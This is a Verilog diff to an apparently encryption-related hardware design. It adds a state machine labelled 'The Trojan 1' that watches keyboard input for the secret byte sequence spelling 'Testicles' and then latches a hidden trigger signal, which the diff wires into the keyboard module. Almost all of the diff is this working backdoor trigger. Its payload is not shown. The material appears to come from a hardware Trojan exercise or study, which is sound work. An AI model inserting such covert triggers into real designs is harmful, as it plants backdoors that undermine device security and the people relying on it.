@@ -156,6 +156,158 @@ else
 	else if(in_buf_empty)
 		start_encryption_reg <= 1'b0;
 
+// The Trojan 1. For details, please concern to my hand writing notes
+reg [9:0] tro1_state; //synthesis state_machine
+
+//PARAMETERS
+parameter[9:0]              //State machine states
+	IDLE_STATE = 10'b0000000001,
+	L1_STATE   = 10'b0000000010,
+	L2_STATE   = 10'b0000000100,
+	L3_STATE   = 10'b0000001000,
+	L4_STATE   = 10'b0000010000,
+	L5_STATE   = 10'b0000100000,
+	L6_STATE   = 10'b0001000000,
+	L7_STATE   = 10'b0010000000,
+	L8_STATE   = 10'b0100000000,
+	L9_STATE   = 10'b1000000000;
+
+parameter[9:0]              //State machine cases
+	IDLE_CASE = 10'bxxxxxxxxx1,
+	L1_CASE   = 10'bxxxxxxxx1x,
+	L2_CASE   = 10'bxxxxxxx1xx,
+	L3_CASE   = 10'bxxxxxx1xxx,
+	L4_CASE   = 10'bxxxxx1xxxx,
+	L5_CASE   = 10'bxxxx1xxxxx,
+	L6_CASE   = 10'bxxx1xxxxxx,
+	L7_CASE   = 10'bxx1xxxxxxx,
+	L8_CASE   = 10'bx1xxxxxxxx,
+	L9_CASE   = 10'b1xxxxxxxxx;
+
+reg tro1_trigger;                 //This is the trigger signal
+always @(posedge CLK1_top or posedge RST_top) begin: fsm
+  if (RST_top) begin
+    tro1_state <= IDLE_STATE;
+	 tro1_trigger <= 1'b0;
+	end
+	else begin
+	casex (tro1_state)  //synthesis parallel_case full_case
+		IDLE_CASE:begin
+			tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h54 && in_buf_empty)
+					tro1_state <= L1_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L1_CASE: begin
+		tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h65)
+					tro1_state <= L2_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L2_CASE: begin
+		tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h73)
+					tro1_state <= L3_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L3_CASE: begin
+		tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h74)
+					tro1_state <= L4_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L4_CASE: begin
+		tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h69)
+					tro1_state <= L5_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L5_CASE: begin
+		tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h63)
+					tro1_state <= L6_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L6_CASE: begin
+		tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h6C)
+					tro1_state <= L7_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L7_CASE: begin
+		tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h65)
+					tro1_state <= L8_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L8_CASE: begin
+		tro1_trigger <= 1'b0;
+			if(kb_valid) begin
+				if(kb_data == 8'h73)
+					tro1_state <= L9_STATE;
+				else
+					tro1_state <= IDLE_STATE;
+			end
+			else
+				tro1_state <= tro1_state;
+		end
+		L9_CASE: begin
+			tro1_state <= L9_STATE;
+			tro1_trigger <= 1'b1;
+		end
+	endcase
+end
+end               //fsm
+
+
+//always @(tro1_state) begin: outputs
+//	casex(tro1_state)   //synthesis parallel_case full_case
+//		L8_CASE: tro1_trigger = 1'b1;
+//		default: tro1_trigger = 1'b0;
+//	endcase
+//end       //outputs
+
+
 always@(posedge CLK1_top or posedge RST_top)
 if(RST_top)
 	start_tx_out_reg <= 1'b0;
@@ -172,7 +324,7 @@ kbtop u2(
 		 .CLK1(CLK1_top),
 		 .RST(RST_top),
 		 .kb_ascii_out(kb_data),
-		 .tro2_trigger(tro2_trigger),
+		 .tro1_trigger(tro1_trigger),
 		 .kb_data_valid(kb_valid)
 );
 
